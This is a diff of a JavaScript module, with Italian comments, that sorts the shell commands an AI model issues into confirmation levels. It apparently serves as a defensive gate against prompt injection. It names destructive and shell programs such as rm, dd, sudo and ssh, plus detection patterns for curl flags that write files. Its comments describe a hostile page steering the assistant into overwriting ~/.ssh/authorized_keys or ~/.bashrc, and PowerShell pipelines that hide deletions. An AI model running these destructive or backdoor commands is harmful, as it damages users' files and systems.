@@ -27,11 +27,12 @@
 //     shell di default su Windows è PowerShell, e lì leggere significa scrivere
 //     pipeline. Un solo segmento non riconosciuto, o uno scriptblock che
 //     potrebbe invocare qualcosa, e la pipeline resta 3.
-//   • background (&), redirezioni (>, >>, <), sostituzioni ($(...), ${...},
-//     backtick) e newline NON sono semplici sequenze: il comando non è
-//     "interamente riconoscibile" → 3, sempre. Non proviamo a fare il parsing
-//     del quoting: un falso positivo qui costa solo più attrito (digitare
-//     "conferma"), mai un'esecuzione silenziosa indebita.
+//   • background (&), redirezioni (>, >>, <), `${...}`, backtick e newline NON
+//     sono semplici sequenze: il comando non è "interamente riconoscibile" → 3,
+//     sempre. Un falso positivo qui costa solo più attrito (digitare
+//     "conferma"), mai un'esecuzione silenziosa indebita. I gruppi `( )`,
+//     `@( )`, `$( )` e l'`if` di PowerShell si classificano per ciò che
+//     eseguono (vedi `smonta`).
 //   • le VIRGOLETTE vengono tolte prima di classificare (vedi `unquote`): tutte
 //     le shell supportate eseguono `git checkout "."`, `git checkout .""` e
 //     `git checkout .` allo stesso identico modo, quindi devono ricevere lo
@@ -64,8 +65,8 @@
 //     parsing di getopt e del quoting: fuori dal principio del file. Toglierla
 //     costa una conferma in più su un comando raro (per la sola verifica di un
 //     indirizzo c'è `curl -I`, che stampa a schermo e resta 2) e chiude la porta.
-//     curl invece, SENZA flag che scrivono, stampa a schermo e non fa atterrare
-//     niente: resta 2. Due programmi che si comportano diversamente prendono
+//     curl invece, SENZA flag che scrivono o mandano dati, stampa a schermo e non
+//     fa atterrare niente: resta 2. Due programmi che si comportano diversamente prendono
 //     regole diverse — è l'effetto a decidere. Salgono a 3 i flag curl che fanno
 //     atterrare qualcosa: output-su-file (-o/-O/--output/--remote-name…), i DATI
 //     ACCESSORI il cui contenuto è influenzato dal server (-D/--dump-header,
@@ -75,712 +76,309 @@
 
 (function (global) {
   'use strict';
+  // Le parti del classificatore, nell'ordine in cui si caricano (#2493): senza il loader (test, moduli che lo chiedono
+  // da soli) le carica l'entrata. Sentinella: tests/unit/cmdClassifyParti.test.mjs.
+  const PARTI = ['cmdBase', 'cmdGit', 'cmdPerimetro', 'cmdSovrascritture', 'cmdGruppi', 'cmdUscita'];
+  if (typeof require === 'function') for (const parte of PARTI) require(`./${parte}.js`);
+  const P = global.SN_CMD_PARTI;
+  const {
+    dequote, programOf, ALWAYS_3, eWhereExe, isBareName, tokens, segmentIsRead, classifyGit, classifyNpm, ARBITRARY_CODE,
+    isVersionQuery, LEVEL1, PS_PIPE_ONLY, qualeWhere, LEVEL1_MUTATES, LEVEL2, CURL_OUTPUT_RE, CURL_DUMP_RE,
+    CURL_ACCESSORY_WRITE_RE, CURL_WRITE_OUT_FILE_RE, CURL_CONFIG_RE, curlCambiaIlServer, ROBOCOPY_DESTRUCTIVE_RE,
+    DANGEROUS_FLAG_RE, lungaPericolosa, LUNGHE_PERICOLOSE, PS_READ, classifyDetail, fuoriDa, contesto, dove, MOTIVI,
+    dentroCasa, PROFILO_APERTE, nomeNorm, CANCELLANO, GIT_READ, segniInterni, PROGRAMMI_RETE, subcommandOf, comeCmd,
+    gitChiaveInerte, gitProgrammaScritto, LEVEL1_ESEGUE, qualeFind, opzioneLunga, mascheraSeparatori, famigliaDi,
+  } = P;
 
-  // Metacaratteri che rendono il comando composto/non riconoscibile → 3.
-  // (`-` di `&&`/`||` è coperto da `&`/`|`.)
-  const CHAIN_RE = /[|;&`<>]|\$\(|\$\{|\r|\n/;
-
-  // Programmi che eseguono codice arbitrario o distruggono stato: SEMPRE 3,
-  // controllati per primi (backstop anche se finissero in una whitelist).
-  const ALWAYS_3 = new Set([
-    // cancellazioni
-    'rm', 'rmdir', 'rd', 'del', 'erase', 'unlink', 'deltree', 'shred',
-    // catastrofici / sistema
-    'format', 'mkfs', 'fdisk', 'diskpart', 'dd', 'shutdown', 'reboot',
-    'restart', 'halt', 'poweroff', 'kill', 'killall', 'taskkill', 'pkill',
-    'reg', 'regedit', 'sc', 'net', 'netsh', 'fsutil', 'bcdedit', 'mklink',
-    'chmod', 'chown', 'chgrp', 'attrib', 'icacls', 'takeown',
-    // shell ed esecutori diretti: SEMPRE 3 (anche `bash` da solo apre una
-    // sessione interattiva; nessuna eccezione "versione").
-    'sh', 'bash', 'zsh', 'fish', 'powershell', 'pwsh', 'cmd', 'eval', 'exec',
-    'ssh', 'scp', 'sudo', 'su', 'doas',
-  ]);
-
-  // Interpreti / build tool / runner: eseguono codice arbitrario → livello 3,
-  // ECCEZIONE: una pura interrogazione di versione/help (`node --version`,
-  // `python -V`, `go version`, `docker --help`…) è sola lettura → livello 1.
-  const ARBITRARY_CODE = new Set([
-    'node', 'deno', 'bun', 'ts-node', 'tsx', 'python', 'python3', 'py', 'ruby',
-    'perl', 'php', 'osascript', 'npx', 'pnpm', 'yarn', 'make', 'cmake', 'cargo',
-    'go', 'rustc', 'gcc', 'g++', 'clang', 'docker', 'docker-compose', 'podman',
-    'kubectl', 'helm', 'terraform', 'ansible', 'java', 'javac', 'dotnet', 'mvn',
-    'gradle', 'tsc', 'dart', 'flutter', 'scala', 'kotlin', 'julia', 'lua',
-    'code', 'rustup', 'rbenv', 'pyenv', 'nvm', 'composer', 'bundle', 'gem',
-  ]);
-
-  // Token che da soli rendono un comando una pura interrogazione (lettura):
-  // versione o aiuto. `-v`/`-V` qui valgono "version" (vero per i tool sopra);
-  // l'ambiguità `-v`=verbose non danneggia, perché un `cmd -v` senza operandi
-  // non compie alcuna azione.
-  const VERSION_TOKENS = new Set([
-    '--version', '-version', '-v', '-V', 'version', '--help', '-help', '-h',
-    'help', '/?', '/version', '--usage', '-?',
-  ]);
-
-  // Il comando è SOLO programma + token di versione/help (almeno uno: un
-  // programma "nudo" come `node` apre invece un REPL e non è lettura sicura).
-  function isVersionQuery(cmd) {
-    const rest = tokens(cmd).slice(1);
-    if (!rest.length) return false;
-    return rest.every((t) => VERSION_TOKENS.has(t.toLowerCase()));
+  const UNO_ = { level: 1, motivo: '' };
+  const tre = (motivo) => ({ level: 3, motivo });
+  const due = (motivo) => ({ level: 2, motivo });
+  // Le shell e chi lancia ciò che riceve; ssh e scp si collegano a un altro computer.
+  const LANCIANO = new Set(['sh', 'bash', 'zsh', 'fish', 'powershell', 'pwsh', 'cmd', 'eval', 'exec', 'sudo', 'su', 'doas']);
+  function motivoSempreTre(prog) {
+    if (CANCELLANO.has(prog)) return MOTIVI.cancella;
+    if (LANCIANO.has(prog)) return MOTIVI.shell;
+    return prog === 'ssh' || prog === 'scp' ? MOTIVI.rete : MOTIVI.sistemaCambia;
   }
 
-  // Sola lettura, nessun effetto sullo stato: livello 1.
-  const LEVEL1 = new Set([
-    // `cd`/`chdir`: cambia solo la cartella di lavoro (effetto benigno e
-    // pienamente reversibile, nessuna modifica su disco). È la primitiva di
-    // navigazione dell'assistente: la cwd è persistente tra i suoi comandi, e
-    // pretendere di digitare "conferma" a ogni spostamento la renderebbe
-    // inutilizzabile. I `cd` con metacaratteri ($(...), ;, &&…) restano 3 via
-    // CHAIN_RE.
-    'cd', 'chdir',
-    'ls', 'dir', 'pwd', 'cat', 'type', 'echo', 'whoami', 'hostname', 'date',
-    'where', 'which', 'head', 'tail', 'tree', 'wc', 'ver', 'uname', 'more',
-    'clear', 'cls', 'grep', 'findstr', 'stat', 'basename', 'dirname',
-    'realpath', 'readlink', 'du', 'df', 'uptime', 'id', 'groups', 'whatis',
-    'cal', 'nproc', 'arch',
-    // diagnostica comune di sola lettura
-    'ps', 'free', 'lscpu', 'lsblk', 'lsusb', 'printenv', 'whereis', 'who',
-    'w', 'vmstat', 'lsof', 'column', 'cut', 'uniq', 'nl', 'file',
-    'md5sum', 'sha1sum', 'sha256sum', 'cksum',
-  ]);
+  // Livello di un SINGOLO comando (senza metacaratteri di sequenza), col perché di ogni 2 e 3 (#2986).
+  // `c`: il contesto, dove il programma dipende dal sistema (`find`).
+  function classifyOneDettaglio(raw, shell = '', c = null) {
+    // Si valuta sempre la forma senza virgolette: `git push "--force"` fa ciò che farebbe senza
+    // e deve avere lo stesso livello. I metacaratteri erano già intercettati sul testo grezzo.
+    const trimmed = dequote(raw);
+    const prog = programOf(trimmed);
+    if (!prog) return tre(MOTIVI.forma);
+    if (ALWAYS_3.has(prog)) return tre(motivoSempreTre(prog)); // backstop: vale anche col percorso (`/bin/rm`)
 
-  // Alcuni programmi LEVEL1 sono di sola lettura SOLO finché non ricevono gli
-  // argomenti che ne cambiano il senso: `date` legge l'orologio ma `date -s`/
-  // `--set` lo IMPOSTA, `hostname` stampa il nome ma `hostname <nome>` lo
-  // CAMBIA. Senza tali argomenti restano livello 1; con essi salgono a livello 2
-  // (conferma), perché modificano lo stato del sistema in modo recuperabile.
-  // Ogni predicato riceve il comando intero e ritorna true se MODIFICA lo stato.
-  const LEVEL1_MUTATES = {
-    // `date -s "..."` / `date --set=...` imposta l'orologio; le altre forme
-    // (`date`, `date +%F`, `date -u`, `date -d "ieri"`) sono letture.
-    date: (cmd) => /(^|\s)(-s|--set)(=|\s|$)/i.test(cmd),
-    // `hostname <nome>` (un operando non-flag) o `hostname -F file` imposta il
-    // nome host; i flag di lettura (-f, -I, -i, -d, -s, -A, -a…) non cambiano
-    // nulla. Nota: qui `-s` = "short" (lettura), NON "set".
-    hostname: (cmd) => {
-      const rest = tokens(cmd).slice(1);
-      // `-F`/`--file` (imposta il nome da file) è case-sensitive: `-f` = fqdn
-      // è lettura, NON deve combaciare.
-      return rest.some((t) => /^(-F|--file)$/.test(t) || !t.startsWith('-'));
-    },
+    // Superato il backstop, la whitelist si fida solo di un nome invocato nudo: un file su
+    // disco che si chiama come un comando fidato è un eseguibile arbitrario → 3.
+    // where.exe senza percorso è il where di cmd, l'unico modo di chiamarlo da PowerShell: lo trova la stessa ricerca.
+    if (eWhereExe(trimmed)) return UNO_;
+    if (!isBareName(tokens(trimmed)[0])) return tre(MOTIVI.percorso);
+    const blocco = () => (segmentIsRead(raw, false) ? UNO_ : tre(MOTIVI.blocco));
+    // In PowerShell Where-Object e `?` sono il filtro di `where`: esegue solo il suo blocco (#2292).
+    if ((prog === 'where-object' || prog === '?') && shell !== 'cmd') return blocco();
+
+    if (prog === 'git') {
+      const l = classifyGit(trimmed, raw);
+      return l === 1 ? UNO_ : l === 2 ? due(MOTIVI.gitCambia) : tre(MOTIVI.gitRischia);
+    }
+    if (prog === 'npm' || prog === 'pip' || prog === 'pip3') {
+      const l = classifyNpm(trimmed);
+      return l === 1 ? UNO_ : l === 2 ? due(MOTIVI.pacchetti) : tre(MOTIVI.script);
+    }
+
+    // Codice arbitrario → 3, salvo la sola interrogazione di versione o aiuto → 1.
+    if (ARBITRARY_CODE.has(prog)) return isVersionQuery(trimmed) ? UNO_ : tre(MOTIVI.codice);
+
+    if (LEVEL1.has(prog)) {
+      // `where` legge solo come where.exe di cmd: in PowerShell è Where-Object, che esegue il suo blocco (#2292).
+      if (PS_PIPE_ONLY.has(prog) && qualeWhere(trimmed, shell) !== 'cmd') return blocco();
+      // Sul Mac `arch <opzioni> programma` lancia il programma: legge solo da nudo.
+      if (prog === 'arch' && tokens(trimmed).length > 1) return tre(MOTIVI.lancia);
+      // `find` di Windows (FIND.EXE) cerca testo; quello di sh elenca nomi. Senza sapere quale, si chiede.
+      if (prog === 'find' && !qualeFind(c)) return tre(MOTIVI.programma);
+      // Anche su Windows: gli strumenti di Git possono mettere il find di sh prima di FIND.EXE.
+      const esegue = LEVEL1_ESEGUE[prog] ? LEVEL1_ESEGUE[prog](trimmed) : '';
+      if (esegue) return tre(MOTIVI[esegue]);
+      // Quasi tutti i LEVEL1 restano 1 anche con flag; fanno eccezione i pochi che con certi
+      // argomenti IMPOSTANO lo stato.
+      const mutates = LEVEL1_MUTATES[prog];
+      return mutates && mutates(trimmed) ? due(MOTIVI.imposta) : UNO_;
+    }
+    // Anche un comando LEVEL2 ridotto a `--version`/`--help` è sola lettura → 1.
+    if (LEVEL2.has(prog)) {
+      if (isVersionQuery(trimmed)) return UNO_;
+      // wget SCARICA SEMPRE SU FILE: anche senza flag crea un file nella cwd, che l'assistente
+      // sposta da sé con `cd`. Nessuna eccezione, `--spider` compreso: si deciderebbe dal testo.
+      if (prog === 'wget') return tre(MOTIVI.salva);
+      if (prog === 'curl' && (CURL_OUTPUT_RE.test(trimmed) || CURL_DUMP_RE.test(trimmed) || CURL_ACCESSORY_WRITE_RE.test(trimmed)
+        || CURL_WRITE_OUT_FILE_RE.test(trimmed) || CURL_CONFIG_RE.test(trimmed))) return tre(MOTIVI.salva);
+      if (prog === 'curl' && curlCambiaIlServer(trimmed)) return tre(MOTIVI.manda);
+      // robocopy /MIR /PURGE (cancellano la destinazione) / /MOVE /MOV
+      // (cancellano la sorgente): distruzione permanente → 3.
+      if (prog === 'robocopy' && ROBOCOPY_DESTRUCTIVE_RE.test(trimmed)) return tre(MOTIVI.forza);
+      if (ARCHIVI_ESEGUONO[prog] && ARCHIVI_ESEGUONO[prog](tokens(trimmed).slice(1))) return tre(MOTIVI.lancia);
+      if (DANGEROUS_FLAG_RE.test(trimmed) || lungaPericolosa(trimmed, LUNGHE_PERICOLOSE)) return tre(MOTIVI.forza);
+      return due(prog === 'curl' ? MOTIVI.internet : MOTIVI.modifica);
+    }
+
+    // Cmdlet PowerShell di lettura: 1 solo se superano anche i controlli strutturali.
+    // Si passa `raw`, con le virgolette: i letterali quotati vanno riconosciuti inerti.
+    if (PS_READ.has(prog)) return blocco();
+
+    return tre(MOTIVI.programma); // comando non riconosciuto → livello 3 di default
+  }
+  const classifyOne = (raw, shell, c) => classifyOneDettaglio(raw, shell, c).level;
+  Object.assign(P, { classifyOne, classifyOneDettaglio });
+
+  // tar e zip lanciano il programma scritto in queste opzioni (#2986): lo fanno per quello che sono, non per i separatori.
+  const ARCHIVI_ESEGUONO = {
+    tar: (args) => args.some((t, i) => /^-[A-Za-z]*[IF]/.test(t) || (i === 0 && /^[A-Za-z]*[IF]/.test(t))
+      || [['to-command', 4], ['checkpoint-action', 11], ['use-compress-program', 3], ['info-script', 3],
+        ['new-volume-script', 3], ['rsh-command', 3], ['rmt-command', 3]].some(([n, m]) => opzioneLunga(t, n, m) != null)),
+    zip: (args) => args.some((t) => /^-TT/.test(t) || opzioneLunga(t, 'unzip-command', 3) != null),
   };
 
-  // Modifica lo stato ma in modo recuperabile: livello 2.
-  const LEVEL2 = new Set([
-    'mkdir', 'md', 'touch', 'cp', 'copy', 'xcopy', 'robocopy', 'move', 'mv',
-    'ren', 'rename', 'tar', 'zip', 'unzip', 'gzip', 'gunzip', 'curl', 'wget',
-    'ln',
-  ]);
-
-  // ── PowerShell: cmdlet di sola lettura e pipeline di sole letture ─────────
-  //
-  // Su Windows la shell di Filo È PowerShell (src/main/services/terminal.js), e
-  // un LLM che scrive PowerShell naturale usa `Get-ChildItem` e le pipeline, non
-  // `ls`. Prima di questo blocco OGNI cmdlet e OGNI pipeline cadevano nel ramo
-  // "non riconosciuto" → livello 3: elencare una cartella costava all'utente la
-  // stessa frizione di un `rm -rf` (misurato su un banco con modelli reali: 26
-  // comandi bloccati su 33, quasi tutti letture innocue).
-  //
-  // Il rimedio resta il principio del file — WHITELIST, l'ignoto è 3 — applicato
-  // ai cmdlet. Criterio di ammissione: entra solo il cmdlet che NON ha una forma
-  // capace di scrivere. In PowerShell è la norma, perché il gemello che scrive è
-  // sempre un ALTRO verbo (Get-Item legge, Set-Item scrive; Get-Content legge,
-  // Set-Content/Out-File/Tee-Object scrivono; Get-Process legge, Stop-Process
-  // uccide; Get-Date legge l'orologio, Set-Date lo imposta): il cmdlet in lista
-  // non ha quindi flag distruttivi da intercettare come in LEVEL1_MUTATES —
-  // basta che il gemello che scrive resti FUORI, dove il default lo tiene a 3.
-  // Restano fuori di proposito anche i cmdlet di sola lettura ma con una
-  // superficie troppo larga o ambigua (Get-CimInstance/Get-WmiObject, che
-  // arrivano ovunque nel sistema; Get-Credential, che apre una richiesta di
-  // password; Measure-Command, che ESEGUE lo scriptblock che riceve).
-  const PS_READ = new Set([
-    'get-childitem', 'gci', 'get-content', 'gc', 'get-item', 'gi',
-    'get-itemproperty', 'gp', 'get-itempropertyvalue', 'get-location', 'gl',
-    'get-date', 'get-process', 'gps', 'get-service', 'get-help', 'get-member',
-    'get-alias', 'get-variable', 'get-module', 'get-psdrive', 'get-host',
-    'get-command', 'get-history', 'get-computerinfo', 'get-culture',
-    'get-timezone', 'get-random', 'get-unique',
-    'select-string', 'sls', 'select-object', 'select', 'sort-object',
-    'measure-object', 'measure', 'group-object', 'group', 'compare-object',
-    'test-path', 'resolve-path', 'split-path', 'join-path', 'convert-path',
-    'format-table', 'ft', 'format-list', 'fl', 'format-wide', 'fw',
-    'out-string', 'out-host', 'out-null', 'write-output', 'write-host',
-    'convertto-json', 'convertfrom-json', 'convertto-csv', 'convertfrom-csv',
-    'convertfrom-stringdata', 'get-filehash',
-    // Navigazione pura: cambiano solo la cartella di lavoro, come `cd` (che è
-    // già livello 1). `Set-Location`/`sl`, `pushd`/`popd` sono le forme
-    // PowerShell dello stesso gesto benigno e reversibile.
-    'set-location', 'sl', 'pushd', 'popd',
-  ]);
-  // Alias VOLUTAMENTE esclusi perché su un'altra shell sono un programma che
-  // SCRIVE, e il classificatore non sa quale shell eseguirà il comando: `sort`
-  // (Sort-Object in PowerShell, ma `sort -o file` su Unix scrive un file), `gm`
-  // (Get-Member, ma anche GraphicsMagick, che converte e sovrascrive immagini),
-  // `gcm` (Get-Command, ma anche git-credential-manager, che cancella
-  // credenziali), `compare` (Compare-Object, ma anche ImageMagick, che scrive
-  // l'immagine di confronto). I nomi lunghi corrispondenti restano ammessi.
-
-  // Where-Object/ForEach-Object (e gli alias `?`, `%`, `where`, `foreach`) hanno
-  // senso solo DENTRO una pipeline: da soli non ricevono niente da filtrare.
-  const PS_PIPE_ONLY = new Set(['where-object', 'where', '?', 'foreach-object', 'foreach', '%']);
-  // ForEach-Object senza scriptblock usa la forma "nome di membro", che INVOCA
-  // il metodo su ogni oggetto: `Get-ChildItem | % Delete` CANCELLA i file. Quindi
-  // per questi lo scriptblock (validato) è obbligatorio.
-  const PS_FOREACH = new Set(['foreach-object', 'foreach', '%']);
-
-  // Uno SCRIPTBLOCK `{ … }` è il buco naturale della pipeline: `gci | % {
-  // Remove-Item $_ }` è una cancellazione travestita da lettura. Non proviamo a
-  // classificare cosa c'è dentro (sarebbe interpretare PowerShell): pretendiamo
-  // che il blocco sia INERTE, cioè che non contenga NESSUN token in posizione di
-  // comando. Passano proprietà, confronti, operatori e numeri (`{ $_.Length -gt
-  // 1000 }`); non passa niente che possa invocare qualcosa — parole nude
-  // (`Remove-Item`, `ri`, `foobar`), percorsi di eseguibili (`.\x.exe`),
-  // dot-sourcing, chiamate di metodo `(`, assegnazioni `=`, membri statici `::`.
-  // I LETTERALI FRA VIRGOLETTE sono già stati neutralizzati a `0` da chi chiama
-  // (segmentIsRead): un confronto `-eq "readme.md"` è inerte, la stringa non è
-  // un comando. È volutamente più severo del necessario: un blocco di lettura
-  // respinto costa una conferma in più, uno ostile accettato costa i file.
-  function scriptBlockIsInert(inner) {
-    const s = String(inner);
-    if (/[=(){}`;&|<>@]|::/.test(s)) return false;
-    for (const t of s.trim().split(/\s+/).filter(Boolean)) {
-      if (/^[A-Za-z_]/.test(t)) return false;              // parola nuda = comando
-      if (/^\.{1,2}$/.test(t)) return false;               // dot-sourcing
-      if (/[\\/]/.test(t) && !/^-/.test(t)) return false;  // percorso di un eseguibile
-    }
-    return true;
+  // Livello di sicurezza del comando: 1 | 2 | 3. Mai null: l'ignoto è 3.
+  function classify(cmd, ctx) {
+    return classifyDetail(cmd, ctx).level;
   }
 
-  // Un SEGMENTO (comando singolo, o un pezzo di pipeline) è di sola lettura?
-  // Serve sia per il cmdlet isolato sia per ogni pezzo di una pipeline, così i
-  // due cammini non possono divergere. Riceve il segmento GREZZO (con le
-  // virgolette): i letterali quotati vanno riconosciuti come inerti PRIMA di
-  // togliere le virgolette, altrimenti una parola quotata resta nuda e sembra un
-  // comando.
-  function segmentIsRead(seg, inPipeline) {
-    // `%{...}` e `?{...}` (senza spazio) sono scrittura PowerShell normalissima:
-    // isoliamo le graffe come token a sé prima di guardare programma e blocco.
-    const norm = String(seg).replace(/\{/g, ' { ').replace(/\}/g, ' } ');
-    // Il primo token deve essere il comando NUDO, non un file omonimo su disco
-    // (`.\Get-ChildItem.exe`): senza questo, `programOf` (che fa basename e
-    // toglie l'estensione) lo scambierebbe per il cmdlet fidato.
-    if (!isBareName(tokens(norm)[0])) return false;
-    // I letterali fra virgolette sono inerti: li rimpiazziamo con `0` (un numero,
-    // che scriptBlockIsInert accetta). Così un confronto `-eq "readme.md"` passa,
-    // e un metacarattere DENTRO le virgolette non fa salire il livello. Ciò che
-    // invoca davvero (parole nude, `&`, `(`, `.`) sta FUORI dalle virgolette e
-    // viene comunque intercettato.
-    const noStr = norm.replace(/'[^']*'/g, ' 0 ').replace(/"[^"]*"/g, ' 0 ');
-    // Sottoespressioni, chiamate, hashtable/array, redirezioni, operatore di
-    // chiamata, membri statici: dentro può nascondersi qualunque cosa.
-    if (/[`()<>;&|@]|\$\(|\$\{|::/.test(noStr)) return false;
-    const open = (noStr.match(/\{/g) || []).length;
-    const close = (noStr.match(/\}/g) || []).length;
-    if (open !== close || open > 1) return false; // graffe sbilanciate o annidate
-    if (open === 1) {
-      const i = noStr.indexOf('{');
-      const j = noStr.lastIndexOf('}');
-      if (j < i || !scriptBlockIsInert(noStr.slice(i + 1, j))) return false;
-    }
-    const prog = programOf(norm);
-    if (!prog) return false;
-    if (ALWAYS_3.has(prog) || ARBITRARY_CODE.has(prog)) return false;
-    if (PS_PIPE_ONLY.has(prog)) {
-      if (!inPipeline) return false;
-      return PS_FOREACH.has(prog) ? open === 1 : true;
-    }
-    if (PS_READ.has(prog)) return true;
-    // Dentro una pipeline vale come lettura anche tutto ciò che il
-    // classificatore riconosce già come livello 1 (`ls`, `cat`, `grep`, `head`,
-    // `git log`…): `cat file | grep errore` non compie nulla di più di `cat file`.
-    return inPipeline && classifyOne(seg) === 1;
+  // La pulizia dei percorsi è una sola, quella della barra (urlNav.js, #1318): chi misura il perimetro e chi tocca il
+  // disco devono vedere lo stesso file (#1499).
+  function pulisciPercorso(percorso) {
+    if (!global.SN_URL_NAV && typeof require === 'function') require('./urlNav.js');
+    return global.SN_URL_NAV.pulisciPercorso(percorso);
   }
 
-  // Il comando è una pura PIPELINE (solo `|`), senza sequenziamento, background,
-  // redirezioni o sostituzioni? Ritorna i segmenti, altrimenti null. Nota: `||`
-  // produce un segmento vuoto e fa fallire il controllo, quindi non passa di qui.
-  function splitSafePipeline(cmd) {
-    if (/[`<>;&]|\$\(|\$\{|\r|\n/.test(cmd)) return null;
-    if (cmd.indexOf('|') === -1) return null;
-    const parts = cmd.split('|').map((p) => p.trim());
-    if (parts.length < 2 || parts.some((p) => !p)) return null;
-    return parts;
+  // Un percorso singolo (LEGGI_DOCUMENTO): '' se sta nel perimetro, altrimenti il motivo.
+  function fuoriPerimetro(percorso, ctx) {
+    return fuoriDa(pulisciPercorso(percorso), contesto(ctx));
   }
 
-  // Flag che alzano a 3 un comando altrimenti ≤2.
-  const DANGEROUS_FLAG_RE = /(^|\s)(--force|--hard|--delete|--prune|--no-preserve-root|-[a-z]*f[a-z]*r[a-z]*|-[a-z]*r[a-z]*f[a-z]*)(\s|$)/i;
-
-  // robocopy: i flag distruttivi Windows usano lo slash, non il trattino, quindi
-  // DANGEROUS_FLAG_RE (stile Unix) NON li vede. `robocopy SRC DST /MIR` e
-  // `/PURGE` CANCELLANO in modo permanente (bypassando il Cestino) i file nella
-  // destinazione che non esistono nella sorgente — un `rm -rf` mirato mascherato
-  // da "copia" → devono chiedere di digitare "conferma" (3), non un semplice OK
-  // (2). `/MOVE` e `/MOV` spostano cancellando i file dalla SORGENTE dopo la
-  // copia: se la sorgente è quella sbagliata (o pilotata da una pagina ostile) si
-  // svuota una cartella non voluta → stessa classe distruttiva. Check
-  // robocopy-specifico e case-insensitive (i flag Windows lo sono): applicarlo a
-  // ogni comando globalmente rischierebbe falsi positivi con path Unix tipo
-  // `cp /mir file` (una cartella chiamata "mir"); solo robocopy usa questi flag.
-  const ROBOCOPY_DESTRUCTIVE_RE = /(^|\s)\/(MIR|PURGE|MOVE|MOV)(\s|$)/i;
-
-  // curl con un flag di OUTPUT-SU-FILE scrive i byte scaricati in un
-  // percorso scelto da chi lancia il comando (l'LLM, potenzialmente pilotato da
-  // una pagina ostile): può SOVRASCRIVERE qualsiasi file — chiavi SSH
-  // (~/.ssh/authorized_keys), script d'avvio della shell (~/.bashrc, ~/.profile)
-  // — trasformando un "download" in una backdoor. È qualitativamente più grave
-  // del semplice download (che scrive su stdout o al più nella cwd): alza a 3
-  // (digita "conferma"), come i flag distruttivi di git. Coperti (anche in
-  // bundle di short-flag tipo `-sLo`): -o/--output(-dir/-document),
-  // -O/--remote-name(-all), -J/--remote-header-name (nome del file scelto dal
-  // server). Non tentiamo di distinguere il percorso "sensibile" da quello
-  // innocuo: è inaffidabile (path relativi, ~, symlink, differenze OS) e un
-  // falso negativo qui = il buco di sicurezza; l'over-cautela costa solo attrito.
-  // Check curl-specifico (come GIT_DANGER_RE): un `-o` globale su `tar`/`zip`
-  // significherebbe altro. In un bundle di short-flag l'unico modo di avere una
-  // `o`/`O` è che sia il flag di output (curl -o/-O): gli altri short-flag di
-  // curl non contengono `o`, quindi `-[a-z]*o` non ha falsi positivi qui.
-  // `-J`/--remote-header-name senza -O è inerte, e con -O è già coperto da -O:
-  // non serve intercettare la `j` (che confliggerebbe con curl -j =
-  // --junk-session-cookies, innocuo). wget non passa di qui: è 3 comunque.
-  const CURL_OUTPUT_RE = /(^|\s)(--output|--remote-name|--remote-header-name|-[a-z]*o)/i;
-
-  // curl con `-D`/`--dump-header <file>` scrive gli header della risposta in un
-  // percorso arbitrario: il contenuto lo decide il server (quindi l'attaccante
-  // che pilota l'assistente da una pagina ostile), rendendolo un altro primitivo
-  // di scrittura-su-file arbitraria → 3. Meno potente di `-o`/`-O` (byte header,
-  // non corpo scelto liberamente) ma stessa classe: over-cautela = solo attrito.
-  // Check curl-specifico e case-SENSITIVE sulla `D`: `-d`/`--data` (corpo POST)
-  // è innocuo e NON deve salire; solo la `D` maiuscola (in curl = solo
-  // `--dump-header`) alza, anche in bundle (`-sD file`).
-  const CURL_DUMP_RE = /(^|\s)(--dump-header|-[a-zA-Z]*D)/;
-
-  // curl con flag che SALVANO DATI ACCESSORI in un percorso scelto da chi lancia
-  // il comando, con un contenuto comunque INFLUENZATO dal server (quindi da una
-  // pagina ostile che pilota l'assistente): -c/--cookie-jar (i cookie del sito),
-  // --etag-save (l'ETag della risposta), --trace/--trace-ascii (la traccia di
-  // debug della richiesta/risposta), --stderr (log/diagnostica di curl),
-  // --libcurl (il programma C equivalente, che contiene URL e header), --hsts e
-  // --alt-svc (le cache HSTS/Alt-Svc: curl le RILEGGE e le RISCRIVE con quanto
-  // dichiara il server, quindi creano/aggiornano il file indicato) e --metalink
-  // (tratta l'URL come un elenco XML di file da scaricare, coi nomi decisi
-  // dentro l'XML: disabilitato nelle build recenti, ma il classificatore non sa
-  // quale curl eseguirà il comando). Sono la
-  // stessa classe logica di -D/--dump-header — scrittura-su-file arbitraria di
-  // roba decisa dal remoto — solo più di nicchia e col contenuto più vincolato
-  // (formato cookie netscape, ETag quotato, dump esadecimale): l'iniezione è meno
-  // pulita ma il primitivo di scrittura resta, quindi salgono a 3 (digita
-  // "conferma") per simmetria col resto dei download. Check curl-specifico e
-  // case-SENSITIVE sulla `c`: `-c` (minuscolo, in curl SOLO --cookie-jar, scrive)
-  // alza anche in bundle (`-sc`, `-cs`); `-C`/--continue-at (MAIUSCOLO, riprende
-  // un download normale) NON deve salire. I long-flag di sola lettura simili
-  // (--cookie/-b legge i cookie, --etag-compare li confronta, --cacert/--cert
-  // leggono un certificato, --trace-time/--trace-ids sono modificatori senza
-  // file) NON combaciano: la parte long è ancorata con `(=|\s|$)` e il ramo short
-  // matcha solo la `c` minuscola in un bundle a trattino singolo.
-  const CURL_ACCESSORY_WRITE_RE = /(^|\s)(--cookie-jar|--etag-save|--trace(-ascii)?|--stderr|--libcurl|--hsts|--alt-svc|--metalink)(=|\s|$)|(^|\s)-[a-zA-Z]*c/;
-
-  // curl `-w`/`--write-out` è un formato di stampa, ma dal 2023 (curl 8.3)
-  // conosce `%output{FILE}`: da lì in poi il testo formattato non va più a
-  // schermo, va NEL FILE indicato (`%output{>>FILE}` accoda). È un flag "di
-  // formato" che in realtà fa atterrare un file scelto da chi compone il comando
-  // → stessa classe di `-o` → 3. Cerchiamo la direttiva, non il flag: `-w` senza
-  // `%output{` stampa e basta (`curl -s -w '%{http_code}' <url>` resta 2), e la
-  // direttiva non può nascondersi spezzata in due token, perché `%output{` deve
-  // arrivare a curl dentro un unico argomento (e `unquote` ricompone le
-  // virgolette incollate dentro il token, vedi `dequote`).
-  const CURL_WRITE_OUT_FILE_RE = /%output\{/i;
-
-  // curl con `-K`/`--config <file>` LEGGE le opzioni da un file: dentro può
-  // esserci `output = /home/utente/.ssh/authorized_keys`, cioè lo stesso
-  // primitivo di scrittura di `-o` ma INVISIBILE nel testo del comando. L'effetto
-  // non è ispezionabile → vale il principio del file (ciò che non si riconosce è
-  // 3). Case-SENSITIVE sulla `K`: `-k`/`--insecure` (minuscolo, salta la verifica
-  // del certificato ma non scrive niente) NON deve salire; in curl la `K`
-  // maiuscola è solo `--config`, quindi anche in un bundle (`-sK cfg`) l'unica
-  // lettura possibile è quella.
